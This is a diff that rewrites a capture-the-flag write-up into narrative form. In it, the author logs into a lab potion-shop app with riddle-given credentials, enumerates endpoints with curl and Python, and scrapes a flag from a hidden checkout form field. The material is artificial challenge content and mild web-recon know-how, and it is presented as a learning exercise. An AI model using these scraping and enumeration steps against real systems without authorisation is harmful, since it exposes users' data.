@@ -4,13 +4,11 @@
 - **Target:** `http://10.240.10.158`
 - **Flag:** `MCTF26{S4f3_An0nym0us_p4yment}`
 
-## Summary
+The riddle handed me a username and password — `mage` / `fireball` — so most of this was just logging in and reading what the site was willing to show an authenticated user. The flag ended up sitting in a hidden form field at checkout.
 
-The challenge riddle gives credentials for the shop user (`mage` / `fireball`). After login, the account page shows a saved “Enchanted Vault Sigil” masked in the UI, ending with `ment}`. Adding an item and visiting checkout reveals the full sigil in a hidden `payment_method` form field, which contains the flag.
+## Poking at the login
 
-## Recon / commands run
-
-### Initial probing
+I started with plain `curl` to see what the front door and the login page looked like:
 
 ```bash
 curl -sS -m 8 http://10.240.10.158/ | head -120
@@ -18,11 +16,7 @@ curl -sS -m 8 -i http://10.240.10.158/login | head -60
 curl -sS -m 8 http://10.240.10.158/login | sed -n '/<main/,/<\/main>/p' | head -120
 ```
 
-Observed: “The Gilded Cauldron” shop; login form fields are `username` and `password`.
-
-### Login with riddle credentials
-
-Riddle hint: “mage was the name… fireball was the pass”.
+What came back was "The Gilded Cauldron" shop, and the login form just wanted `username` and `password`. The riddle hint was pretty on the nose: "mage was the name… fireball was the pass". So I logged in with a Python session:
 
 ```python
 python3 - <<'PY'
@@ -35,14 +29,16 @@ print('mage' in r.text.lower(), 'logout' in r.text.lower())
 PY
 ```
 
-Output:
-
 ```text
 200 http://10.240.10.158/
 True True
 ```
 
-### Authenticated endpoint discovery
+That told me I was in — the `mage` and `logout` strings were both there.
+
+## Where I could go once logged in
+
+Next I pulled the links off the homepage and then swept a handful of likely endpoints:
 
 ```python
 python3 - <<'PY'
@@ -55,7 +51,7 @@ print(sorted(links))
 PY
 ```
 
-Output included: `/account`, `/cart`, `/orders`, `/potion/*`, `/logout`.
+That turned up `/account`, `/cart`, `/orders`, `/potion/*`, `/logout`. Then the broader sweep:
 
 ```python
 python3 - <<'PY'
@@ -68,9 +64,11 @@ for p in ['/account','/profile','/orders','/cart','/contact','/bard','/messages'
 PY
 ```
 
-Interesting: `/account` 200, `/orders` 200, `/cart` 200, `/checkout` 200.
+The interesting ones: `/account` 200, `/orders` 200, `/cart` 200, `/checkout` 200.
 
-### Inspect account (masked payment card)
+## The masked sigil on my account
+
+I went to `/account` and dumped the page:
 
 ```python
 python3 - <<'PY'
@@ -82,13 +80,11 @@ print(r.text)
 PY
 ```
 
-Observed in account page:
+There was a saved payment method called "Enchanted Vault Sigil", issued by Royal Bank of Eldoria, with the sigil masked as `•••••••••••••••••••••••••ment}`. That trailing `ment}` was a bit of a giveaway that the masked value was the flag.
 
-- Saved payment method: “Enchanted Vault Sigil”
-- Masked sigil: `•••••••••••••••••••••••••ment}`
-- Issuer: Royal Bank of Eldoria
+## Checkout gives it away
 
-### Add item to cart and inspect checkout
+I added an item to the cart and went to checkout:
 
 ```python
 python3 - <<'PY'
@@ -103,7 +99,7 @@ print(m[2800:6000])
 PY
 ```
 
-Observed checkout form:
+And there it was, sitting in the hidden `payment_method` input:
 
 ```html
 <form method="post" action="/payment/pay">
@@ -115,7 +111,9 @@ Observed checkout form:
 </form>
 ```
 
-## Final extraction
+## Pulling the flag out
+
+Rather than eyeball it, I just scraped the field:
 
 ```python
 python3 - <<'PY'
@@ -128,8 +126,12 @@ print(re.search(r'name="payment_method" value="([^"]+)"', r.text).group(1))
 PY
 ```
 
-Output:
-
 ```text
 MCTF26{S4f3_An0nym0us_p4yment}
 ```
+
+## What I took from it
+
+- The riddle credentials were the whole first step; without `mage` / `fireball` there's no account page to read.
+- The UI masked the saved payment method, but the checkout form trusted the browser with the full value in a hidden input.
+- A regex against `name="payment_method" value="..."` was all it took to get the flag.
